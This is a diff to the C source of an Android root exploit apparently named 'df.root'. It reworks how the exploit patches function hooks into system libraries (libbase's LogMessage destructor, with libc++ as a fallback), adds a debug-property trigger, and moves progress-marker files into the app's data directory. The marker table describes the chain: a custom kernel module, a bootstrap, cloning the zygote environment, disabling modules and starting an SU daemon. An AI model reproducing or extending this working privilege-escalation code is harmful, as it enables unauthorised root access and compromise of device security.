@@ -482,6 +482,7 @@ static int patch_hook(const char *lib, const char *sym,
 
 static int createOrphanProcess(void) {
     printf("Triggering hook...\n");
+    __system_property_set("debug.dfroot.trigger", "1");
     int pid = fork();
     if (pid < 0) { printf("Failed to create orphan: %s\n", strerror(errno)); return -1; }
     if (pid == 0) {
@@ -571,15 +572,18 @@ static int exploit(void) {
     int rc = 3;
     if (patch_helper()) goto done;
     if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libc++.so",
-                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+    int hook_rc = patch_hook("/system/lib64/libbase.so",
+                             "_ZN7android4base10LogMessageD2Ev",
                              libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                              &g_libcxx_r);
-    /* Target selection returns 1 before writing. libbase's logging destructor
-     * also runs when init reaps an orphan, and may have more executable slack. */
-    if (hook_rc == 1)
+    if (hook_rc != 0)
         hook_rc = patch_hook("/system/lib64/libbase.so",
                              "_ZN7android4base10LogMessageD1Ev",
+                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                             &g_libcxx_r);
+    if (hook_rc != 0)
+        hook_rc = patch_hook("/system/lib64/libc++.so",
+                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                              libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                              &g_libcxx_r);
     if (hook_rc) goto done;
@@ -595,25 +599,25 @@ static int exploit(void) {
         const char *msg;
         int         rc;
     } markers[] = {
-        { "/dev/df",    "libc++: loading custom module",                    -1 },
-        { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
-        { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
-        { "/dev/dfm_target_ok", "bootstrap: /vendor/lib64/libstagefrighthw.so exists", -1 },
-        { "/dev/dfm_target_missing", "bootstrap: WARNING - target library missing",    -1 },
-        { "/dev/dfm_boot_ok",   "bootstrap: /data/user_de/0/df.root/bootstrap exists", -1 },
-        { "/dev/dfm_boot_missing", "bootstrap: ERROR - bootstrap binary missing",      1 },
-        { "/dev/dfm_ksud_ok",   "bootstrap: ksud/apd binary exists",                 -1 },
-        { "/dev/dfm_ksud_missing", "bootstrap: ERROR - ksud/apd binary missing",      1 },
-        { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
-        { "/dev/dfm2",  "bootstrap: cloning zygote env",                    -1 },
-        { "/dev/dfmw0", "bootstrap: WARNING - clone zygote env failed",     -1 },
-        { "/dev/dfm3",  "bootstrap: setting partitions ro",                 -1 },
-        { "/dev/dfmw1", "bootstrap: WARNING - set partitions ro failed",    -1 },
-        { "/dev/dfm4",  "bootstrap: disabling ksu modules",                 -1 },
-        { "/dev/dfme1", "bootstrap: ERROR - disable modules failed",         1 },
-        { "/dev/dfm5",  "bootstrap: starting SU daemon",                    -1 },
-        { "/dev/dfm6",  "ksud start: SUCCESS",                               0 },
-        { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
+        { "/dev/df",                        "libc++: loading custom module",                    -1 },
+        { "/data/user_de/0/df.root/dfm0",   "kernel module: launching bootstrap",               -1 },
+        { "/data/user_de/0/df.root/dfm1",   "bootstrap: loading app preferences file",          -1 },
+        { "/data/user_de/0/df.root/dfm_target_ok", "bootstrap: /vendor/lib64/libstagefrighthw.so exists", -1 },
+        { "/data/user_de/0/df.root/dfm_target_missing", "bootstrap: WARNING - target library missing",    -1 },
+        { "/data/user_de/0/df.root/dfm_boot_ok",   "bootstrap: /data/user_de/0/df.root/bootstrap exists", -1 },
+        { "/data/user_de/0/df.root/dfm_boot_missing", "bootstrap: ERROR - bootstrap binary missing",      1 },
+        { "/data/user_de/0/df.root/dfm_ksud_ok",   "bootstrap: ksud/apd binary exists",                 -1 },
+        { "/data/user_de/0/df.root/dfm_ksud_missing", "bootstrap: ERROR - ksud/apd binary missing",      1 },
+        { "/data/user_de/0/df.root/dfme0",  "bootstrap: ERROR - reading prefs failed",           1 },
+        { "/data/user_de/0/df.root/dfm2",   "bootstrap: cloning zygote env",                    -1 },
+        { "/data/user_de/0/df.root/dfmw0",  "bootstrap: WARNING - clone zygote env failed",     -1 },
+        { "/data/user_de/0/df.root/dfm3",   "bootstrap: setting partitions ro",                 -1 },
+        { "/data/user_de/0/df.root/dfmw1",  "bootstrap: WARNING - set partitions ro failed",    -1 },
+        { "/data/user_de/0/df.root/dfm4",   "bootstrap: disabling ksu modules",                 -1 },
+        { "/data/user_de/0/df.root/dfme1",  "bootstrap: ERROR - disable modules failed",         1 },
+        { "/data/user_de/0/df.root/dfm5",   "bootstrap: starting SU daemon",                    -1 },
+        { "/data/user_de/0/df.root/dfm6",   "ksud start: SUCCESS",                               0 },
+        { "/data/user_de/0/df.root/dfme2",  "ksud start: ERROR - ksud nonzero exit",             1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
 
